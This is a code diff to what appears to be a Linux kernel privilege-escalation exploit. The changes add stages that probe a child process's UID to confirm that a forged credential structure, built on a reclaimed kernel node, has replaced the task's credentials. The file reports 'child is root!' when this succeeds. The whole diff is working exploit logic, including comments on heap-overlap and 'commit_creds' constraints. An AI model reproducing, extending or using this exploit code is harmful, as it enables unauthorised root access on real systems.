@@ -218,20 +218,54 @@ namespace lsprivilege::session::victim {
         return 1;
     }
 
-    int32_t verify_w2_stage(void *context) {
-        auto *stage = static_cast<struct w2_stage_context *>(context);
+    /* One 'C' probe: returns 1 and fills uid when the child answered. */
+    static int32_t probe_child_uid(struct w2_stage_context *stage,
+                                   uint32_t *uid) {
         if (write(stage->pipes.cmd_write.get(), "C", 1) != 1) return 0;
-
-        uint32_t child_uid = 9999;
-        if (read_verify_timeout(stage->pipes.uid_read.get(), &child_uid,
-                                sizeof(child_uid)) !=
-            static_cast<ssize_t>(sizeof(child_uid))) {
+        if (read_verify_timeout(stage->pipes.uid_read.get(), uid,
+                                sizeof(*uid)) !=
+            static_cast<ssize_t>(sizeof(*uid))) {
             pr_warning("child uid read timed out (3s); child silent\n");
             return 0;
         }
+        return 1;
+    }
+
+    int32_t verify_w2_stage(void *context) {
+        auto *stage = static_cast<struct w2_stage_context *>(context);
+        uint32_t child_uid = 9999;
+        if (!probe_child_uid(stage, &child_uid)) return 0;
         pr_info("child uid = %u\n", child_uid);
         if (child_uid != 0) return 0;
         pr_success("child is root!\n");
+        return 1;
+    }
+
+    int32_t capture_w2_baseline(void *context) {
+        auto *stage = static_cast<struct w2_stage_context *>(context);
+        uint32_t uid = 0;
+        if (!probe_child_uid(stage, &uid)) return 0;
+        stage->baseline_uid = uid;
+        pr_info("fake cred baseline uid = %u\n", uid);
+        return 1;
+    }
+
+    int32_t verify_w2_landed_stage(void *context) {
+        auto *stage = static_cast<struct w2_stage_context *>(context);
+        uint32_t child_uid = 0;
+        if (!probe_child_uid(stage, &child_uid)) return 0;
+        /* The fake cred is the reclaimed node itself: usage|uid share bytes
+         * with the rb pointer block, so a landed task->cred swap shows up as
+         * a changed (pointer-fragment) uid, not zero. The worker normalizes
+         * ids via setresuid(0,0,0) after fork; commit_creds' BUG_ON forbids
+         * setresuid on the parked child itself. */
+        if (child_uid == stage->baseline_uid) {
+            pr_info("child uid = %u (baseline %u); write missed\n", child_uid,
+                    stage->baseline_uid);
+            return 0;
+        }
+        pr_success("fake cred landed; child uid %u -> %u\n",
+                   stage->baseline_uid, child_uid);
         return 1;
     }
 
